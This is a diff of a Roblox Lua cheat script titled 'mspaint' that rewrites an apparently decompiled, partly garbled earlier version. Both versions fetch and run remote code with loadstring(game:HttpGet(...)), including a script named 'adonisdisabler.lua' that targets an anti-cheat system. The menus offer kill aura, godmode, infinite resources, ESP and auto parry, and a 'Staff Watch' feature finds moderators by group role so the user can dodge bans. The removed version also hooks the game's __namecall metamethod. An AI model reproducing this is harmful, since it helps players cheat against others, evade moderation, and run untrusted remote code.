@@ -1,537 +1,1474 @@
-Library = loadstring(game:HttpGet("https://raw.githubusercontent.com/Springtrappy/Obsidian-Modded/refs/heads/main/Library.lua"))()
-UILibrary = loadstring(game:HttpGet("https://raw.githubusercontent.com/Springtrappy/Obsidian-Modded/refs/heads/main/Library.lua"))()
-Library = loadstring(game:HttpGet("https://raw.githubusercontent.com/Springtrappy/Obsidian-Modded/refs/heads/main/Library.lua"))()
-UILibrary = loadstring(game:HttpGet("https://raw.githubusercontent.com/Springtrappy/Obsidian-Modded/refs/heads/main/Library.lua"))()
-SaveManager = loadstring(game:HttpGet("https://raw.githubusercontent.com/Springtrappy/Obsidian-Modded/refs/heads/main/addons/SaveManager.lua"))()
-ThemeManager = loadstring(game:HttpGet("https://raw.githubusercontent.com/Springtrappy/Obsidian-Modded/refs/heads/main/addons/ThemeManager.lua"))()
-ThemeManager:SetLibrary(loadstring(game:HttpGet("https://raw.githubusercontent.com/Springtrappy/Obsidian-Modded/refs/heads/main/Library.lua"))())
-ThemeManager:SetDefaultTheme({
-    AccentColor = "3a3a3a",
-    BackgroundColor = "0a0a0a",
-    FontColor = "ffffff",
-    FontFace = "Code",
-    MainColor = "141414",
-    OutlineColor = "222222"
-})
-local loading1 = Library:CreateLoading({ Title = "mspaint", Icon = 95816097006870, TotalSteps = 4 })
-local setmessage2 = loading1:SetMessage("Initializing...")
-local setdescription3 = loading1:SetDescription("Waiting for game to load...")
-local isLoaded4 = game:IsLoaded()
-local setcurrentstep4 = loading1:SetCurrentStep(1)
-local setdescription5 = loading1:SetDescription("Loading configuration...")
+local o = "https://raw.githubusercontent.com/Springtrappy/Obsidian-Modded/refs/heads/main/"
+local upv_24 = assert(loadstring(game:HttpGet(o .. "Library.lua")), "Failed to load Library script")()
+local r = assert(loadstring(game:HttpGet(o .. "addons/SaveManager.lua")), "Failed to load SaveManager script")()
+P = assert(loadstring(game:HttpGet(o .. "addons/ThemeManager.lua")), "Failed to load ThemeManager script")()
+local function I()
+    task.spawn(function()
+        local ok_2, result = pcall(function()
+            assert(loadstring(game:HttpGet("https://raw.githubusercontent.com/Steve-Bloks/adonis/refs/heads/main/adonisdisabler.lua", true)), "Failed to load Adonis disabler script")()
+        end)
+        assert(ok_2, "Adonis disabler execution crashed: " .. tostring(result))
+    end)
+end
+P:SetLibrary(upv_24)
+P:SetDefaultTheme({ FontFace = "Code", FontColor = "ffffff", MainColor = "141414", AccentColor = "3a3a3a", BackgroundColor = "0a0a0a", OutlineColor = "222222" })
+local Z = assert(upv_24:CreateLoading({ Title = "mspaint", Icon = 95816097006870, TotalSteps = 4 }), "Failed to create Loading interface")
+Z:SetMessage("Initializing...")
+Z:SetDescription("Waiting for game to load...")
+if not game:IsLoaded() then
+    game.Loaded:Wait()
+end
+Z:SetCurrentStep(1)
+Z:SetDescription("Loading configuration...")
 task.wait(0.5)
-local setcurrentstep6 = loading1:SetCurrentStep(2)
-local showsidebarpage7 = loading1:ShowSidebarPage(true)
-local players5 = game.Players
-local localPlayer6 = players5.LocalPlayer
-local label8 = loading1.Sidebar:AddLabel("User: LocalPlayer")
-local label9 = loading1.Sidebar:AddLabel("Version: v3.0.0")
+Z:SetCurrentStep(2)
+Z:ShowSidebarPage(true)
+Z.Sidebar:AddLabel("User: " .. game.Players.LocalPlayer.Name)
+Z.Sidebar:AddLabel("Version: v3.0.0")
 task.wait(0.5)
-local setcurrentstep10 = loading1:SetCurrentStep(3)
-local setdescription11 = loading1:SetDescription("Ready to start!")
+Z:SetCurrentStep(3)
+Z:SetDescription("Ready to start!")
 task.wait(0.5)
-local setcurrentstep12 = loading1:SetCurrentStep(4)
-local continue13 = loading1:Continue()
-local window14 = Library:CreateWindow({
-    Title = "mspaint",
-    Footer = "version: example",
-    Icon = 95816097006870,
-    NotifySide = "Right"
-})
-local tab15 = window14:AddTab("Main", "user")
-local tab16 = window14:AddTab("Kill Aura", "crosshair")
-local tab17 = window14:AddTab("Animation Player", "Activity")
-local tab18 = window14:AddTab("Visuals", "eye")
-local tab19 = window14:AddTab("Misc", "command")
-local tab20 = window14:AddTab("UI Settings", "settings")
-SaveManager:SetLibrary(loadstring(game:HttpGet("https://raw.githubusercontent.com/Springtrappy/Obsidian-Modded/refs/heads/main/Library.lua"))())
-SaveManager:IgnoreThemeSettings()
-SaveManager:SetIgnoreIndexes({ [1] = "MenuKeybind" })
-SaveManager:SetFolder("angrel.lol/best-chain-script")
-SaveManager:SetSubFolder("Main")
-ThemeManager:SetFolder("angrel.lol")
-SaveManager:BuildConfigSection(tab20)
-ThemeManager:ApplyToTab(tab20)
-local leftgroupbox21 = tab15:AddLeftGroupbox("Main Settings")
-local rightgroupbox22 = tab15:AddRightGroupbox("Combat & Exploit")
-local rightgroupbox23 = tab15:AddRightGroupbox("Risk Detection")
-local leftgroupbox24 = tab16:AddLeftGroupbox("Tomahawk Kill Aura")
-local leftgroupbox25 = tab16:AddLeftGroupbox("Auto Parry")
-local rightgroupbox26 = tab16:AddRightGroupbox("Kill Aura Settings")
-local leftgroupbox27 = tab17:AddLeftGroupbox("Animation Configuration")
-local leftgroupbox28 = tab18:AddLeftGroupbox("Global Settings for ESP")
-local leftgroupbox29 = tab18:AddLeftGroupbox("Chain ESP")
-local rightgroupbox30 = tab18:AddRightGroupbox("Scrap ESP")
-local leftgroupbox31 = tab18:AddLeftGroupbox("Player ESP")
-local leftgroupbox32 = tab18:AddLeftGroupbox("Lighting")
-local leftgroupbox33 = tab19:AddLeftGroupbox("Miscellaneous Settings")
-local Lighting = game:GetService("Lighting")
-local ambient8 = Lighting.Ambient
-local outdoorAmbient9 = Lighting.OutdoorAmbient
-local clockTime10 = Lighting.ClockTime
-local brightness11 = Lighting.Brightness
-local fogStart12 = Lighting.FogStart
-local fogEnd13 = Lighting.FogEnd
-local getChildren14 = Lighting:GetChildren()
-local Workspace = game:GetService("Workspace")
-local currentCamera16 = Workspace.CurrentCamera
-local getChildren17 = currentCamera16:GetChildren()
-local toggle34 = leftgroupbox28:AddToggle("EspDistanceScale", { Text = "Get smaller if farther", Default = false })
-local toggle35 = leftgroupbox28:AddToggle("ChamsEnabled", { Text = "Chams ESP", Default = false })
-local toggle36 = leftgroupbox28:AddToggle("ArrowsEnabled", { Text = "Enable OOB Arrows", Default = false })
-local toggle37 = leftgroupbox21:AddToggle("infalljustnotammo", {
-    Text = "Infinite all(just not ammo) <font color=\"#ff0000\">[Risky]</font>",
-    Default = false,
-    Callback = function(state) if state then Library:Notify() end end
-})
-local toggle38 = leftgroupbox21:AddToggle("RunSpeedToggle", {
-    Text = "Enable Custom RunSpeed",
-    Default = false,
-    Callback = function(state)
-        if not state then
-            local service20 = game:GetService("Players")
-            local localPlayer21 = players5.LocalPlayer
-            local character22 = localPlayer6.Character
-            local child23 = game.Players.LocalPlayer.Character:FindFirstChild("RunSpeed", true)
-        end 
+Z:SetCurrentStep(4)
+Z:Continue()
+local T = assert(upv_24:CreateWindow({ Title = "mspaint", Footer = "version: example", Icon = 95816097006870, NotifySide = "Right" }), "Failed to create Main Window")
+local A = assert(T:AddTab("Main", "user"), "Failed to add Main Tab")
+local u = assert(T:AddTab("Kill Aura", "crosshair"), "Failed to add Kill Aura Tab")
+local x = assert(T:AddTab("Animation Player", "Activity"), "Failed to add Animation Player Tab")
+local C = assert(T:AddTab("Visuals", "eye"), "Failed to add Visuals Tab")
+local E = assert(T:AddTab("Misc", "command"), "Failed to add Misc Tab")
+local O = assert(T:AddTab("UI Settings", "settings"), "Failed to add Settings Tab")
+r:SetLibrary(upv_24)
+r:IgnoreThemeSettings()
+r:SetIgnoreIndexes({ "MenuKeybind" })
+r:SetFolder("angrel.lol/best-chain-script")
+r:SetSubFolder("Main")
+P:SetFolder("angrel.lol")
+local J = A.AddLeftGroupbox
+r:BuildConfigSection(O)
+P:ApplyToTab(O)
+local M = assert(J(A, "Main Settings"), "Failed to add Left Main Groupbox")
+J = assert(A:AddRightGroupbox("Combat & Exploit"), "Failed to add Right Main Groupbox")
+local V = assert(A:AddRightGroupbox("Risk Detection"), "Failed to add Risk Groupbox")
+local R = assert(u:AddLeftGroupbox("Tomahawk Kill Aura"), "Failed to add Tomahawk Groupbox")
+local K = assert(u:AddLeftGroupbox("Auto Parry"), "Failed to add Parry Groupbox")
+local e = assert(u:AddRightGroupbox("Kill Aura Settings"), "Failed to add KA Settings Groupbox")
+local p = assert(x:AddLeftGroupbox("Animation Configuration"), "Failed to add Anim Config Groupbox")
+local F8 = assert(C:AddLeftGroupbox("Global Settings for ESP"), "Failed to add Global ESP Groupbox")
+local X = assert(C:AddLeftGroupbox("Chain ESP"), "Failed to add Chain ESP Groupbox")
+local L8 = assert(C:AddRightGroupbox("Scrap ESP"), "Failed to add Scrap ESP Groupbox")
+local S8 = assert(C:AddLeftGroupbox("Player ESP"), "Failed to add Player ESP Groupbox")
+local b8 = assert(C:AddLeftGroupbox("Lighting"), "Failed to add Lighting Groupbox")
+local v8 = assert(E:AddLeftGroupbox("Miscellaneous Settings"), "Failed to add Misc Groupbox")
+local upv_25 = { "Testing Management", "Server Moderator", "Game Moderator", "Administrator", "Developer+", "Manager", "Owner", "Holder" }
+local upv_26 = nil
+local upv_27 = false
+local upv_28 = {  }
+local upv_29 = {  }
+local upv_30 = assert(game:GetService("Lighting"), "Lighting service missing")
+local ambient = upv_30.Ambient
+local outdoorambient = upv_30.OutdoorAmbient
+local clocktime = upv_30.ClockTime
+local brightness = upv_30.Brightness
+local fogstart = upv_30.FogStart
+local fogend = upv_30.FogEnd
+local upv_36 = {  }
+local function upv_38(arg1)
+    assert(arg1 and arg1:IsA("Atmosphere"), "Invalid atmosphere instance for storage")
+    if not upv_36[arg1] then
+        upv_36[arg1] = { Density = arg1.Density, Color = arg1.Color, Decay = arg1.Decay, Offset = arg1.Offset, Haze = arg1.Haze, Glare = arg1.Glare }
     end
-})
-local slider39 = leftgroupbox21:AddSlider("RunSpeedValue", {
-    Text = "RunSpeed Modifier",
-    Default = 16,
-    Max = 100,
-    Min = 1,
-    Rounding = 0
-})
-local toggle40 = rightgroupbox22:AddToggle("GodmodeToggle", {
-    Text = "Godmode <font color=\"#ff0000\">[Risky]</font>",
-    Default = false,
-    Callback = function(state) if state then Library:Notify() end end
-})
-local toggle41 = rightgroupbox22:AddToggle("FaceChainToggle", {
-    Text = "Face CHAIN",
-    Default = false,
-    Callback = function(state) if state then Library:Notify() end end
-})
-local toggle42 = leftgroupbox24:AddToggle("KillAuraToggle", {
-    Text = "Kill Aura <font color=\"#ff0000\">[Risky]</font>",
-    Default = false,
-    Callback = function(state) if state then Library:Notify() end end
-})
-local toggle43 = leftgroupbox24:AddToggle("TomahawkAnimToggle", { Text = "Tomahawk hit animations", Default = true })
-local toggle44 = leftgroupbox25:AddToggle("AutoParryToggle", {
-    Text = "Enable Auto Parry",
-    Default = false,
-    Callback = function(state) if state then Library:Notify() end end
-})
-local slider45 = leftgroupbox25:AddSlider("ChainParryRange", {
-    Text = "Chain range",
-    Default = 15,
-    Max = 50,
-    Min = 5,
-    Rounding = 0
-})
-local slider46 = leftgroupbox25:AddSlider("ChainParryCooldown", {
-    Text = "parry cooldown",
-    Default = 10,
-    Max = 75,
-    Min = 0,
-    Rounding = 1
-})
-local slider47 = rightgroupbox26:AddSlider("KillAuraInterval", {
-    Text = "Kill Aura Interval",
-    Default = 0.35,
-    Max = 1,
-    Min = 0.2,
-    Rounding = 2
-})
-local slider48 = rightgroupbox26:AddSlider("KillAuraRange", {
-    Text = "Kill Aura Range",
-    Default = 25,
-    Max = 100,
-    Min = 10,
-    Rounding = 0
-})
-local toggle49 = leftgroupbox27:AddToggle("AnimSpeederToggle", { Text = "Animation speeder", Default = false })
-local slider50 = leftgroupbox27:AddSlider("AnimSpeedValue", {
-    Text = "Speed",
-    Default = 1,
-    Max = 30,
-    Min = 1,
-    Rounding = 1
-})
-local toggle51 = leftgroupbox32:AddToggle("FullBrightToggle", {
-    Text = "Full bright",
-    Default = false,
-    Callback = function(state)
-        if not state then
-            Lighting.Ambient = Lighting.Ambient
-            local v29 = Lighting.Ambient == Lighting.Ambient
-            Lighting.OutdoorAmbient = Lighting.OutdoorAmbient
-            local v30 = Lighting.OutdoorAmbient == Lighting.OutdoorAmbient
-            Lighting.ClockTime = Lighting.ClockTime
-            local v31 = Lighting.ClockTime == Lighting.ClockTime
-            Lighting.Brightness = Lighting.Brightness
-            local v32 = Lighting.Brightness == Lighting.Brightness
-        end 
-    end
-})
-local toggle52 = leftgroupbox32:AddToggle("NoFogToggle", {
-    Text = "No fog",
-    Default = false,
-    Callback = function(state)
-        if not state then
-            Lighting.FogStart = Lighting.FogStart
-            local v34 = Lighting.FogStart == Lighting.FogStart
-            Lighting.FogEnd = Lighting.FogEnd
-            local v35 = Lighting.FogEnd == Lighting.FogEnd
-            local getChildren36 = Lighting:GetChildren()
-            local currentCamera37 = Workspace.CurrentCamera
-            local getChildren38 = currentCamera16:GetChildren()
-        end 
-    end
-})
-local toggle53 = leftgroupbox32:AddToggle("NoBlurToggle", { Text = "No blur", Default = false })
-local toggle54 = leftgroupbox33:AddToggle("UnlockCameraToggle", { Text = "Unlock Camera", Default = false })
-local toggle55 = rightgroupbox23:AddToggle("StaffWatch", {
-    Text = "Staff Watch",
-    Default = false,
-    Callback = function(state) if state then Library:Notify() end end
-})
-local dropdown56 = rightgroupbox23:AddDropdown("StaffActionDropdown", {
-    Text = "Staff Action",
-    Default = 1,
-    Values = { [1] = "Notify", [2] = "Kick" },
-    Multi = false
-})
-local dropdown57 = rightgroupbox23:AddDropdown("RolesToDetectDropdown", {
-    Text = "Roles to detect",
-    Default = 1,
-    Values = {
-        [1] = "Testing Management",
-        [2] = "Server Moderator",
-        [3] = "Game Moderator",
-        [4] = "Administrator",
-        [5] = "Developer+",
-        [6] = "Manager",
-        [7] = "Owner",
-        [8] = "Holder"
-    },
-    Multi = true
-})
-local button58 = rightgroupbox23:AddButton({
-    Text = "Test Staff Watch",
-    Func = function()
-        local getPlayers42 = players5:GetPlayers()
-        assert(type(getPlayers42) == "table")
-        local localPlayer44 = players5.LocalPlayer
-        local localPlayer46 = players5.LocalPlayer
-        local getRoleInGroup47 = Players.OtherPlayer:GetRoleInGroup(15440770)
-        Library:Notify() 
-    end
-})
-local toggle59 = leftgroupbox29:AddToggle("ChainEspEnabled", {
-    Text = "Enable Chain ESP",
-    Default = false,
-    Callback = function(state) if state then Library:Notify() end end
-})
-local dropdown60 = leftgroupbox29:AddDropdown("ChainBoxType", {
-    Text = "Box Type",
-    Default = "Corners",
-    Values = {
-        [1] = "2D Box",
-        [2] = "3D Box",
-        [3] = "Corners",
-        [4] = "Highlight"
-    },
-    Multi = false
-})
-local toggle61 = leftgroupbox29:AddToggle("ChainBox", { Text = "Display Box", Default = true })
-local res49 = Color3.fromRGB(255, 0, 0)
-local colorpicker62 = toggle61:AddColorPicker("ChainBoxColor", { Title = "ESP Color", Default = res49 })
-local toggle63 = leftgroupbox29:AddToggle("ChainTracer", { Text = "Tracer", Default = true })
-local res50 = Color3.fromRGB(255, 0, 0)
-local colorpicker64 = toggle63:AddColorPicker("ChainTracerColor", { Title = "Tracer Color", Default = res50 })
-local toggle65 = leftgroupbox29:AddToggle("ChainName", { Text = "Name", Default = true })
-local res51 = Color3.fromRGB(255, 255, 255)
-local colorpicker66 = toggle65:AddColorPicker("ChainNameColor", { Title = "Name Color", Default = res51 })
-local toggle67 = leftgroupbox29:AddToggle("ChainDistance", { Text = "Distance", Default = true })
-local res52 = Color3.fromRGB(255, 255, 255)
-local colorpicker68 = toggle67:AddColorPicker("ChainDistanceColor", { Title = "Distance Color", Default = res52 })
-local toggle69 = leftgroupbox29:AddToggle("ChainHealth", { Text = "Health / Attributes", Default = true })
-local res53 = Color3.fromRGB(255, 255, 255)
-local colorpicker70 = toggle69:AddColorPicker("ChainHealthColor", { Title = "Health Color", Default = res53 })
-local toggle71 = rightgroupbox30:AddToggle("ScrapEspEnabled", {
-    Text = "Enable Scrap ESP",
-    Default = false,
-    Callback = function(state) if state then Library:Notify() end end
-})
-local dropdown72 = rightgroupbox30:AddDropdown("ScrapBoxType", {
-    Text = "Box Type",
-    Default = "Corners",
-    Values = {
-        [1] = "2D Box",
-        [2] = "3D Box",
-        [3] = "Corners",
-        [4] = "Highlight"
-    },
-    Multi = false
-})
-local toggle73 = rightgroupbox30:AddToggle("ScrapBox", { Text = "Display Box", Default = true })
-local res55 = Color3.fromRGB(0, 255, 0)
-local colorpicker74 = toggle73:AddColorPicker("ScrapBoxColor", { Title = "ESP Color", Default = res55 })
-local toggle75 = rightgroupbox30:AddToggle("ScrapTracer", { Text = "Tracer", Default = true })
-local res56 = Color3.fromRGB(0, 255, 0)
-local colorpicker76 = toggle75:AddColorPicker("ScrapTracerColor", { Title = "Tracer Color", Default = res56 })
-local toggle77 = rightgroupbox30:AddToggle("ScrapText", { Text = "Name / Distance", Default = true })
-local res57 = Color3.fromRGB(255, 255, 255)
-local colorpicker78 = toggle77:AddColorPicker("ScrapTextColor", { Title = "Text Color", Default = res57 })
-local toggle79 = leftgroupbox31:AddToggle("PlayerEspEnabled", {
-    Text = "Enable Player ESP",
-    Default = false,
-    Callback = function(state) if state then Library:Notify() end end
-})
-local dropdown80 = leftgroupbox31:AddDropdown("PlayerBoxType", {
-    Text = "Box Type",
-    Default = "Corners",
-    Values = {
-        [1] = "2D Box",
-        [2] = "3D Box",
-        [3] = "Corners",
-        [4] = "Highlight"
-    },
-    Multi = false
-})
-local toggle81 = leftgroupbox31:AddToggle("PlayerBox", { Text = "Display Box", Default = true })
-local res59 = Color3.fromRGB(0, 0, 255)
-local colorpicker82 = toggle81:AddColorPicker("PlayerBoxColor", { Title = "ESP Color", Default = res59 })
-local toggle83 = leftgroupbox31:AddToggle("PlayerTracer", { Text = "Tracer", Default = true })
-local res60 = Color3.fromRGB(0, 0, 255)
-local colorpicker84 = toggle83:AddColorPicker("PlayerTracerColor", { Title = "Tracer Color", Default = res60 })
-local toggle85 = leftgroupbox31:AddToggle("PlayerName", { Text = "Name / Distance", Default = true })
-local res61 = Color3.fromRGB(255, 255, 255)
-local colorpicker86 = toggle85:AddColorPicker("PlayerNameColor", { Title = "Text Color", Default = res61 })
-local toggle87 = leftgroupbox21:AddToggle("AutoCollectScrap", {
-    Text = "Auto Collect Scrap",
-    Default = false,
-    Callback = function(state) if state then Library:Notify() end end
-})
-for _i7 = 1, 8 do
-    local res_2 = Color3.new(1, 1, 1)
-    local res_3 = Vector2.new(0, 0)
-    local res_4 = Vector2.new(0, 0)
-    local res_5 = Vector2.new(0, 0)
-    local drawline = Drawing.new("Line") 
 end
-local res103 = Color3.new(1, 1, 1)
-local res104 = Vector2.new(0, 0)
-local res105 = Vector2.new(0, 0)
-local res106 = Vector2.new(0, 0)
-local drawsquare107 = Drawing.new("Square")
-drawsquare107.Filled = false
-for _i8 = 1, 13 do
-    local res_6 = Color3.new(1, 1, 1)
-    local res_7 = Vector2.new(0, 0)
-    local res_8 = Vector2.new(0, 0)
-    local res_9 = Vector2.new(0, 0)
-    local drawline_1 = Drawing.new("Line") 
-end
-local res173 = Color3.new(1, 1, 1)
-local res174 = Vector2.new(0, 0)
-local res175 = Vector2.new(0, 0)
-local res176 = Vector2.new(0, 0)
-local drawtext177 = Drawing.new("Text")
-drawtext177.Center = true
-drawtext177.Outline = true
-drawtext177.Font = 2
-local leftgroupbox88 = tab20:AddLeftGroupbox("settings extra")
-local button89 = leftgroupbox88:AddButton("Unload Script", function() Library:Unload() end)
-SaveManager:LoadAutoloadConfig()
-ThemeManager:LoadDefault()
-Library:Notify()
-local httpGet179 = game:HttpGet("https://raw.githubusercontent.com/Steve-Bloks/adonis/refs/heads/main/adonisdisabler.lua", true)
-task.spawn(function(...)
-    loadstring(game:HttpGet("https://raw.githubusercontent.com/Steve-Bloks/adonis/refs/heads/main/adonisdisabler.lua"))()
-    assert(tostring(nil) == "nil") 
-end)
-local RunService = game:GetService("RunService")
-local ReplicatedStorage = game:GetService("ReplicatedStorage")
-local localPlayer183 = service20.LocalPlayer
-local child184 = ReplicatedStorage:WaitForChild("GameStuff")
-local child185 = child184:WaitForChild("ItemAnimations")
-local child186 = child185:WaitForChild("Tomahawk")
-local items9 = { "Swing1", "Swing2", "Swing3" }
-for _, item9 in ipairs(items9) do
-    local child_5 = child186:WaitForChild(item9) 
-end
-local res190 = os.clock()
-local mt191 = getrawmetatable(game)
-local namecall192 = mt191.__namecall
-mt191.__namecall = function(self, ...)
-    local res195, res196 = select(2, self, Instance_cb193arg2, Instance_cb193arg3)
-    local method197 = getnamecallmethod() 
-end
-task.spawn(function(...)
-    while true do
-        task.wait(0.8) 
-    end 
-end)
-RunService.RenderStepped:Connect(function(dt) end)
-task.spawn(function(...)
-    while true do
-        task.wait(0.1) 
-    end 
-end)
-local wrap211 = coroutine.wrap(function(arg1, arg2, arg3)
-    while true do
-        local res = math.max(0.01, 0.35)
-        task.wait(0.35) 
+local function upv_39(arg1)
+    assert(arg1 and arg1:IsA("Atmosphere"), "Invalid atmosphere instance for restoration")
+    local c = upv_36[arg1]
+    if c then
+        arg1.Density = c.Density
+        arg1.Color = c.Color
+        arg1.Decay = c.Decay
+        arg1.Offset = c.Offset
+        arg1.Haze = c.Haze
+        arg1.Glare = c.Glare
     end
-    local res206 = math.max(0.01, 0.35)
-    local items4 = { res206, 0.35, 0.35, 0.35 }
-    for _, item4 in ipairs(items4) do
-        local res_1 = math.max(0.01, item4)
-        task.wait(0.35) 
-    end 
+end
+for i, val in ipairs(upv_30:GetChildren()) do
+    if val:IsA("Atmosphere") then
+        upv_38(val)
+    end
+end
+local upv_40 = assert(game:GetService("Workspace"), "Workspace service missing")
+local upv_41 = assert(upv_40.CurrentCamera, "Current Camera object missing")
+if upv_41 then
+    for i, val in ipairs(upv_41:GetChildren()) do
+        if val:IsA("Atmosphere") then
+            upv_38(val)
+        end
+    end
+end
+F8:AddToggle("EspDistanceScale", { Text = "Get smaller if farther", Default = false })
+F8:AddToggle("ChamsEnabled", { Text = "Chams ESP", Default = false })
+F8:AddToggle("ArrowsEnabled", { Text = "Enable OOB Arrows", Default = false })
+M:AddToggle("infalljustnotammo", { Text = "Infinite all(just not ammo) <font color=\"#ff0000\">[Risky]</font>", Default = false, Callback = function(arg1)
+    if arg1 then
+        upv_24:Notify("This feature is Risky of \"Infinite all\" Please be careful", 6)
+    else
+        upv_24:Notify("Infinite all(just not ammo) disabled.", 3)
+    end
+end })
+M:AddToggle("RunSpeedToggle", { Text = "Enable Custom RunSpeed", Default = false, Callback = function(arg1)
+    if not arg1 then
+        local o = assert(game:GetService("Players").LocalPlayer, "LocalPlayer missing during speed callback").Character
+        if o then
+            local Y = o:FindFirstChild("RunSpeed", true)
+            if Y and upv_26 then
+                upv_27 = true
+                Y.Value = upv_26
+                upv_27 = false
+            end
+        end
+    end
+end })
+M:AddSlider("RunSpeedValue", { Text = "RunSpeed Modifier", Default = 16, Min = 1, Max = 100, Rounding = 0 })
+J:AddToggle("GodmodeToggle", { Text = "Godmode <font color=\"#ff0000\">[Risky]</font>", Default = false, Callback = function(arg1)
+    if arg1 then
+        upv_24:Notify("This feature is Risky of \"Godmode\" Please be careful", 6)
+    else
+        upv_24:Notify("Godmode disabled.", 3)
+    end
+end })
+J:AddToggle("FaceChainToggle", { Text = "Face CHAIN", Default = false, Callback = function(arg1)
+    if arg1 then
+        upv_24:Notify("facing chain now", 3)
+    else
+        upv_24:Notify("No longer facing chain", 3)
+    end
+end })
+R:AddToggle("KillAuraToggle", { Text = "Kill Aura <font color=\"#ff0000\">[Risky]</font>", Default = false, Callback = function(arg1)
+    if arg1 then
+        upv_24:Notify("This feature is Risky of \"Kill Aura\" Please be careful", 6)
+    else
+        upv_24:Notify("Kill Aura disabled.", 3)
+    end
+end })
+R:AddToggle("TomahawkAnimToggle", { Text = "Tomahawk hit animations", Default = true })
+K:AddToggle("AutoParryToggle", { Text = "Enable Auto Parry", Default = false, Callback = function(arg1)
+    if arg1 then
+        upv_24:Notify("This feature is Risky of \"Auto Parry\" Please be careful", 6)
+    else
+        upv_24:Notify("Auto Parry setup disabled.", 3)
+    end
+end })
+K:AddSlider("ChainParryRange", { Text = "Chain range", Default = 15, Min = 5, Max = 50, Rounding = 0 })
+K:AddSlider("ChainParryCooldown", { Text = "parry cooldown", Default = 10, Min = 0, Max = 75, Rounding = 1 })
+e:AddSlider("KillAuraInterval", { Text = "Kill Aura Interval", Default = 0.35, Min = 0.2, Max = 1, Rounding = 2 })
+e:AddSlider("KillAuraRange", { Text = "Kill Aura Range", Default = 25, Min = 10, Max = 100, Rounding = 0 })
+p:AddToggle("AnimSpeederToggle", { Text = "Animation speeder", Default = false })
+p:AddSlider("AnimSpeedValue", { Text = "Speed", Default = 1, Min = 1, Max = 30, Rounding = 1 })
+b8:AddToggle("FullBrightToggle", { Text = "Full bright", Default = false, Callback = function(arg1)
+    if not arg1 then
+        upv_30.Ambient = ambient
+        upv_30.OutdoorAmbient = outdoorambient
+        upv_30.ClockTime = clocktime
+        upv_30.Brightness = brightness
+    end
+end })
+b8:AddToggle("NoFogToggle", { Text = "No fog", Default = false, Callback = function(arg1)
+    if not arg1 then
+        upv_30.FogStart = fogstart
+        upv_30.FogEnd = fogend
+        for idx, val in ipairs(upv_30:GetChildren()) do
+            if val:IsA("Atmosphere") then
+                upv_39(val)
+            end
+        end
+        local c = upv_40.CurrentCamera
+        if c then
+            for i, val in ipairs(c:GetChildren()) do
+                if val:IsA("Atmosphere") then
+                    upv_39(val)
+                end
+            end
+        end
+    end
+end })
+b8:AddToggle("NoBlurToggle", { Text = "No blur", Default = false })
+v8:AddToggle("UnlockCameraToggle", { Text = "Unlock Camera", Default = false })
+V:AddToggle("StaffWatch", { Text = "Staff Watch", Default = false, Callback = function(arg1)
+    if arg1 then
+        upv_24:Notify("Staff Watch enabled.", 3)
+    else
+        upv_24:Notify("Staff Watch disabled.", 3)
+    end
+end })
+V:AddDropdown("StaffActionDropdown", { Text = "Staff Action", Values = { "Notify", "Kick" }, Default = 1, Multi = false })
+V:AddDropdown("RolesToDetectDropdown", { Text = "Roles to detect", Values = upv_25, Default = 1, Multi = true })
+V:AddButton({ Text = "Test Staff Watch", Func = function()
+    local P, Z, T, s, E, j, O
+    local d = false
+    local c = {  }
+    local o = assert(upv_24.Options and upv_24.Options.RolesToDetectDropdown, "Roles dropdown configuration missing")
+    if o and o.Value then
+        if type(o.Value) == "table" then
+            for key, val in pairs(o.Value) do
+                P = key
+                if val then
+                    table.insert(c, P)
+                end
+            end
+        elseif type(o.Value) == "string" then
+            table.insert(c, o.Value)
+        end
+    end
+    if #c == 0 then
+        c = upv_25
+    end
+    for idx, v in ipairs(assert(game:GetService("Players"):GetPlayers(), "Failed to get player array")) do
+        if v ~= game:GetService("Players").LocalPlayer then
+            Z, T = pcall(function()
+                return v:GetRoleInGroup(15440770)
+            end)
+            if Z and T then
+                for i, val in ipairs(c) do
+                    if T == val then
+                        d = true
+                        E = upv_24.Options
+                        j = E
+                        if E then
+                            j = upv_24.Options.StaffActionDropdown
+                            break
+                        end
+                        O = j
+                        if j then
+                            O = j.Value
+                            break
+                        end
+                        s = O
+                        if not O then
+                            s = "Notify"
+                            break
+                        end
+                        E = v.Name .. " of " .. T .. " has joined the game we kicked you to prevent bans."
+                        if s == "Kick" then
+                            upv_24:Notify("[Test] Action set to Kick. Message: " .. E, 5)
+                            break
+                        end
+                        upv_24:Notify("[Test Notify] " .. E, 5)
+                        break
+                        break
+                    end
+                end
+            end
+            if d then
+                break
+            end
+        end
+    end
+    if not d then
+        upv_24:Notify("[Test] No staff members with the selected roles are currently in your server.", 5)
+    end
+end })
+assert(X:AddToggle("ChainEspEnabled", { Text = "Enable Chain ESP", Default = false, Callback = function(arg1)
+    if arg1 then
+        upv_24:Notify("Chain ESP enabled.", 3)
+    else
+        upv_24:Notify("Chain ESP disabled.", 3)
+    end
+end }), "Failed to create Chain ESP Toggle")
+X:AddDropdown("ChainBoxType", { Values = { "2D Box", "3D Box", "Corners", "Highlight" }, Default = "Corners", Multi = false, Text = "Box Type" })
+X:AddToggle("ChainBox", { Text = "Display Box", Default = true }):AddColorPicker("ChainBoxColor", { Default = Color3.fromRGB(255, 0, 0), Title = "ESP Color" })
+X:AddToggle("ChainTracer", { Text = "Tracer", Default = true }):AddColorPicker("ChainTracerColor", { Default = Color3.fromRGB(255, 0, 0), Title = "Tracer Color" })
+X:AddToggle("ChainName", { Text = "Name", Default = true }):AddColorPicker("ChainNameColor", { Default = Color3.fromRGB(255, 255, 255), Title = "Name Color" })
+X:AddToggle("ChainDistance", { Text = "Distance", Default = true }):AddColorPicker("ChainDistanceColor", { Default = Color3.fromRGB(255, 255, 255), Title = "Distance Color" })
+X:AddToggle("ChainHealth", { Text = "Health / Attributes", Default = true }):AddColorPicker("ChainHealthColor", { Default = Color3.fromRGB(255, 255, 255), Title = "Health Color" })
+assert(L8:AddToggle("ScrapEspEnabled", { Text = "Enable Scrap ESP", Default = false, Callback = function(arg1)
+    if arg1 then
+        upv_24:Notify("Scrap ESP enabled.", 3)
+    else
+        upv_24:Notify("Scrap ESP disabled.", 3)
+    end
+end }), "Failed to create Scrap ESP Toggle")
+L8:AddDropdown("ScrapBoxType", { Values = { "2D Box", "3D Box", "Corners", "Highlight" }, Default = "Corners", Multi = false, Text = "Box Type" })
+L8:AddToggle("ScrapBox", { Text = "Display Box", Default = true }):AddColorPicker("ScrapBoxColor", { Default = Color3.fromRGB(0, 255, 0), Title = "ESP Color" })
